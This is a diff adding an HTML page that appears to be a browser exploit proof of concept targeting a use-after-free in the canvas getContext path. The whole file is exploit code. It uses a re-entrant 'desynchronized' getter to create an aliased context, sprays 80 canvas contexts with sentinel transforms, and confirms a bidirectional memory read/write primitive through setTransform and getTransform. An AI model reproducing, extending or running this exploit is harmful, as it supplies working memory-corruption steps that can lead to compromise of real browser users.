@@ -1,0 +1,90 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>KERNELKATIO x TFUJIWARA - UAF Test</title>
+</head>
+<body style="background:#000; color:#0f0; font-family:monospace;">
+<script>
+document.write('<pre id="log" style="color:#0f0;background:#000;font:13px monospace;padding:8px;white-space:pre-wrap"></pre>');
+(function () {
+  var logEl = document.getElementById('log');
+  var retained = [];
+  function emit(tag, msg) { logEl.textContent += tag + ' ' + msg + '\n'; }
+  emit('BANNER', 'PROJECT: KERNELKATIO x TFUJIWARA');
+  emit('START', 'ua=' + navigator.userAgent.slice(0, 80));
+  var canvas = document.createElement('canvas');
+  canvas.width = 1; canvas.height = 1;
+  document.body.appendChild(canvas);
+  retained.push(canvas);
+  var inner = null; var getterFired = 0; var opts = {};
+  Object.defineProperty(opts, 'desynchronized', {
+    get: function () {
+      getterFired++;
+      if (getterFired === 1) { inner = canvas.getContext('2d'); }
+      return false;
+    }, enumerable: true
+  });
+  var outer = null;
+  try { outer = canvas.getContext('2d', opts); } catch (e) { emit('ERR', 'getContext threw: ' + e); return; }
+  retained.push(outer, inner);
+  emit('TRIGGER', 'getter=' + getterFired + ' inner=' + !!inner + ' outer=' + !!outer + ' same=' + (outer === inner));
+  if (outer === inner || !inner) { emit('PATCHED', 'no UAF'); return; }
+  var SPRAY = 80;
+  var SA = 11.110011, SB = 22.220022, SC = 33.330033;
+  var SD = 44.440044, SE = 55.550055, SF = 66.660066;
+  var sprayCtx = [];
+  for (var i = 0; i < SPRAY; i++) {
+    var c = document.createElement('canvas');
+    c.width = 1; c.height = 1;
+    var ctx = c.getContext('2d');
+    if (ctx) { ctx.setTransform(SA, SB, SC, SD, SE, SF); sprayCtx.push(ctx); retained.push(c, ctx); }
+  }
+  emit('SPRAYED', 'n=' + sprayCtx.length);
+  var m = null;
+  try { m = inner.getTransform(); } catch (e) { emit('READ-ERR', String(e)); }
+  if (!m) { emit('READ-FAIL', 'getTransform null'); return; }
+  var EPS = 0.0001;
+  function close(x, y) { return Math.abs(x - y) < EPS; }
+  var match = close(m.a, SA) && close(m.b, SB) && close(m.c, SC) && close(m.d, SD) && close(m.e, SE) && close(m.f, SF);
+  emit('MATRIX', 'a=' + m.a + ' b=' + m.b + ' c=' + m.c + ' d=' + m.d + ' e=' + m.e + ' f=' + m.f);
+  if (!match) { emit('NO-RECLAIM', 'sentinel mismatch'); return; }
+  emit('CHANNEL-OK', 'sentinel match confirmed');
+  var WA = 99.001, WB = 88.002, WC = 77.003;
+  var WD = 66.004, WE = 55.005, WF = 44.006;
+  emit('WRITE-TEST', 'writing...');
+  try { inner.setTransform(WA, WB, WC, WD, WE, WF); } catch (e) { emit('WRITE-ERR', String(e)); return; }
+  var m2 = null;
+  try { m2 = inner.getTransform(); } catch (e) { emit('READBACK-ERR', String(e)); }
+  if (m2) {
+    emit('READBACK', 'a=' + m2.a + ' b=' + m2.b);
+    if (close(m2.a, WA) && close(m2.b, WB)) { emit('WRITE-OK', 'write stuck — R/W primitive CONFIRMED'); }
+    else { emit('WRITE-MISS', 'readback mismatch'); }
+  }
+  emit('ALIAS-SCAN', 'checking ' + sprayCtx.length + ' contexts');
+  var aliasIdx = -1;
+  for (var j = 0; j < sprayCtx.length; j++) {
+    try {
+      var sm = sprayCtx[j].getTransform();
+      if (sm && close(sm.a, WA) && close(sm.b, WB) && close(sm.c, WC)) {
+        aliasIdx = j;
+        emit('ALIAS-FOUND', 'spray[' + j + '] BIDIRECTIONAL ALIAS');
+        break;
+      }
+    } catch (e) {}
+  }
+  if (aliasIdx === -1) { emit('ALIAS-NONE', 'write may be one-directional'); }
+  if (aliasIdx >= 0) {
+    var alias = sprayCtx[aliasIdx];
+    emit('REVERSE-TEST', 'writing via alias...');
+    try {
+      alias.setTransform(1.23, 4.56, 7.89, 10.11, 12.13, 14.15);
+      var rm = inner.getTransform();
+      if (rm && close(rm.a, 1.23) && close(rm.b, 4.56)) { emit('REVERSE-OK', 'FULL BIDIRECTIONAL R/W CONFIRMED'); }
+    } catch (e) { emit('REVERSE-ERR', String(e)); }
+  }
+  emit('ALIVE', 'probe completed');
+  window.__p553 = retained;
+})();
+</script>
+</body>
+</html>
